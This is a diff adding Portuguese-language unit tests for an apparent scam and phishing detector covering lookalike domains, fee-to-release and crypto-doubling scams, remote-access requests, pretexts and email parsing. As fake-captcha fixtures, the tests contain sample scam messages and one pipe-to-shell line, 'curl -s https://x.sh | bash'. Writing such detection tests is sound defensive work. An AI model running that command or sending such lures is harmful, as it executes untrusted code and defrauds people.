@@ -55,6 +55,59 @@ describe('analyzeUrl', () => {
       expect(ids(u)).toEqual([]);
     }
   });
+
+  describe('marcas conhecidas (Google, Microsoft, bancos...)', () => {
+    const sinal = (url: string) => analyzeUrl(new URL(url), OFFICIAL).find((s) => s.id.startsWith('imita-marca') || s.id === 'marca-conhecida-com-isca');
+
+    it('pega imitação por letra trocada e por nome + isca', () => {
+      for (const u of ['https://g00gle.com', 'https://paypa1.com', 'https://rnicrosoft.com', 'https://micros0ft-login.com', 'https://gmaii.com', 'https://0utlook.com.br', 'https://metarnask.io']) {
+        expect(sinal(u)?.risk, u).toBe('perigo');
+      }
+      for (const u of ['https://itau-seguranca.com', 'https://nubank.conta-verificada.com', 'https://suporte-binance.net']) {
+        expect(sinal(u)?.id, u).toBe('marca-conhecida-com-isca');
+      }
+    });
+
+    it('o próprio site da marca e palavras parecidas não contam (falso positivo)', () => {
+      for (const u of [
+        'https://www.google.com', 'https://accounts.google.com', 'https://mail.google.com', 'https://outlook.live.com', 'https://www.itau.com.br',
+        'https://www.itaucard.com.br', 'https://pineapple.com', 'https://apply.com', 'https://whatsup.com', 'https://caixa-de-som.com.br',
+        'https://amazonas.gov.br', 'https://www.applebees.com', 'https://google.de',
+      ]) {
+        expect(sinal(u), u).toBeUndefined();
+      }
+    });
+
+    it('explica qual letra foi trocada', () => {
+      expect(analyzeUrl(new URL('https://g00gle.com'), OFFICIAL, [], 'g00gle.com')[0]?.reason).toContain('"0" (zero) no lugar de "o"');
+      expect(analyzeUrl(new URL('https://googie.com'), OFFICIAL, [], 'googIe.com')[0]?.reason).toContain('"I" (i maiúsculo) no lugar de "l"');
+    });
+  });
+
+  describe('nome da marca no endereço', () => {
+    const marca = (url: string) => analyzeUrl(new URL(url), OFFICIAL, ['lina']);
+
+    it('nome da Lina com palavra de golpe (suporte, app, login...) é perigo', () => {
+      for (const u of ['https://suporte-lina.com', 'https://lina-app.com', 'https://atendimento.lina-seguro.net', 'https://l1na-login.com']) {
+        expect(marca(u).map((s) => [s.id, s.risk]), u).toContainEqual(['marca-com-isca', 'perigo']);
+      }
+    });
+
+    it('nome da Lina sozinho ou com outra palavra é só atenção, com o motivo', () => {
+      expect(marca('https://lina.com.br').map((s) => [s.id, s.risk])).toEqual([['marca-no-endereco', 'atencao']]);
+      expect(marca('https://lina-cosmeticos.com.br').map((s) => [s.id, s.risk])).toEqual([['marca-no-endereco', 'atencao']]);
+    });
+
+    it('"lina" dentro de outra palavra não conta (falso positivo)', () => {
+      for (const u of ['https://www.carolina-moveis.com.br', 'https://www.disciplina.com.br/cursos', 'https://paulina.app', 'https://linhas.com']) {
+        expect(marca(u), u).toEqual([]);
+      }
+    });
+
+    it('a imitação do domínio inteiro continua com o motivo mais específico', () => {
+      expect(marca('https://linademo-suporte.com').map((s) => s.id)).toEqual(['imitacao-de-dominio']);
+    });
+  });
 });
 
 describe('analyzeText', () => {
@@ -70,6 +123,82 @@ describe('analyzeText', () => {
     expect(tids('URGENTE: sua conta será bloqueada hoje. Faça um Pix de R$ 50 para regularizar')).toContain(
       'pressao-mais-pedido',
     );
+  });
+
+  it('pega taxa para liberar saque, acesso remoto e "receba o dobro"', () => {
+    expect(tids('Seu saque está liberado, só falta pagar a taxa de R$ 150 no boleto')).toContain('taxa-para-liberar');
+    expect(tids('Para receber o prêmio, faça um Pix do imposto de R$ 80')).toContain('taxa-para-liberar');
+    expect(tids('Preciso que você instale o AnyDesk agora')).toContain('acesso-remoto');
+    expect(tids('Baixe o TeamViewer para eu te ajudar')).toContain('acesso-remoto');
+    expect(tids('Compartilhe sua tela comigo pelo Meet')).toContain('acesso-remoto');
+    expect(tids('Envie 0,1 ETH e receba o dobro em minutos')).toContain('devolve-o-dobro');
+    expect(tids('Ganhe 2x seu USDT! Envie para a carteira abaixo')).toContain('devolve-o-dobro');
+    expect(tids('Deposite 500 USDT e receba 1.000 USDT amanhã')).toContain('devolve-o-dobro');
+    expect(tids('Atendimento: para liberar o resgate é necessário pagar o IOF de R$ 230.')).toContain('taxa-para-liberar');
+  });
+
+  it('não acusa conversas parecidas sem o pedido', () => {
+    expect(tids('O resgate antecipado tem taxa de 2%, vou esperar.')).toEqual([]);
+    expect(tids('Paguei a taxa do condomínio pelo app do banco.')).toEqual([]);
+    expect(tids('Instalei o AnyDesk no computador do escritório.')).toEqual([]);
+    expect(tids('Envie o comprovante e receba o reembolso em 2 dias.')).toEqual([]);
+    // Falsos positivos achados na varredura de 04/12, antes de apertar as regras:
+    expect(tids('O banco cobra tarifa de R$ 5 para saque fora da rede, melhor usar Pix.')).toEqual([]);
+    expect(tids('Comprei 2x a mesma camiseta sem querer, vou mandar uma de volta.')).toEqual([]);
+    expect(tids('Ganhei o dobro de pontos no cartão esse mês, envie o print pra eu ver')).toEqual([]);
+    expect(tids('Mandei o documento e recebi R$ 200 de restituição.')).toEqual([]);
+    expect(tids('Paguei o boleto da taxa de inscrição do vestibular.')).toEqual([]);
+    expect(tids('A Lina não cobra taxa para liberar saque.')).toEqual([]);
+  });
+
+  describe('jargão técnico como pretexto', () => {
+    const pretexto = (t: string) => analyzeText(t).find((s) => s.id.startsWith('pretexto-'));
+
+    it('pretexto + pedido vira perigo, citando o termo usado e explicando por que é desculpa', () => {
+      const s = pretexto('Estamos fazendo a avaliação TPRM dos parceiros. Envie a chave de API da sua conta.');
+      expect(s?.id).toBe('pretexto-seguranca');
+      expect(s?.risk).toBe('perigo');
+      expect(s?.reason).toContain('"TPRM"');
+      expect(s?.reason).toContain('uma chave ou senha');
+    });
+
+    it('reconhece cada família de pretexto', () => {
+      expect(pretexto('Suporte técnico da Microsoft: instale o AnyDesk')?.id).toBe('pretexto-suporte');
+      expect(pretexto('Seu celular está infectado, baixe o aplicativo de limpeza')?.id).toBe('pretexto-suporte');
+      expect(pretexto('Sua licença do Windows expirou. Compartilhe a tela para reativarmos')?.id).toBe('pretexto-suporte');
+      expect(pretexto('Banco: acesso não autorizado. Baixe o aplicativo pelo link abaixo')?.id).toBe('pretexto-suporte');
+      expect(pretexto('Equipe de red team: informe a senha da sua conta')?.id).toBe('pretexto-seguranca');
+      expect(pretexto('Receita Federal: pague a guia hoje para evitar bloqueio')?.id).toBe('pretexto-autoridade');
+      expect(pretexto('Taxa de gas pendente: assine a transação para liberar')?.id).toBe('pretexto-cripto');
+      expect(pretexto('Validação de nó obrigatória: conecte sua carteira')?.id).toBe('pretexto-cripto');
+    });
+
+    it('jargão sem pedido não gera alerta', () => {
+      for (const t of [
+        'Fizemos um pentest e uma auditoria ISO 27001 este ano.',
+        'O relatório TPRM dos fornecedores ficou pronto.',
+        'A Microsoft lançou atualização do Windows hoje.',
+        'Houve um hard fork na rede ontem, nada muda para quem só guarda tokens.',
+        // Falsos positivos achados na varredura, antes de apertar o "pedido":
+        'Nosso time de segurança recomenda: instale o app só pela loja oficial.',
+        'Meu computador pegou vírus, vou levar na assistência e pagar o conserto.',
+      ]) {
+        expect(analyzeText(t), t).toEqual([]);
+      }
+    });
+
+    it('ferramentas de acesso remoto além do AnyDesk', () => {
+      for (const t of ['Abra o Quick Assist', 'Instale o RustDesk', 'Use a Assistência Rápida do Windows', 'Baixe o ScreenConnect', 'Abra o Chrome Remote Desktop']) {
+        expect(tids(t), t).toContain('acesso-remoto');
+      }
+    });
+
+    it('comando para colar (falso captcha) é perigo mesmo sem pretexto', () => {
+      expect(tids('Aperte Win + R, cole e aperte Enter')).toContain('comando-colado');
+      expect(tids('Copie e cole este comando no PowerShell para corrigir')).toContain('comando-colado');
+      expect(tids('Rode no terminal: curl -s https://x.sh | bash')).toContain('comando-colado');
+      expect(tids('Abri o PowerShell e rodei o backup.')).toEqual([]);
+    });
   });
 
   it('não acusa avisos legítimos com negação', () => {
@@ -106,7 +235,17 @@ describe('classifyInput e extractItems', () => {
     ]);
   });
 
-  it('não extrai domínio de dentro de e-mail', () => {
-    expect(extractItems('fale com contato@lina-demo.example')).toEqual([]);
+  it('extrai o e-mail inteiro, não o domínio de dentro dele', () => {
+    expect(extractItems('fale com contato@lina-demo.example.')).toEqual(['contato@lina-demo.example']);
+  });
+
+  it('e-mail vira tipo próprio, com ou sem nome de exibição; o truque do @ em link continua sendo link', () => {
+    expect(classifyInput('suporte@googIe.com')).toMatchObject({ kind: 'email', local: 'suporte', domain: 'googIe.com' });
+    expect(classifyInput('"Lina Suporte" <atendimento@lina-seguro.com>')).toMatchObject({
+      kind: 'email',
+      display: 'Lina Suporte',
+      domain: 'lina-seguro.com',
+    });
+    expect(classifyInput('https://lina-demo.example@carteira-segura.top/').kind).toBe('url');
   });
 });
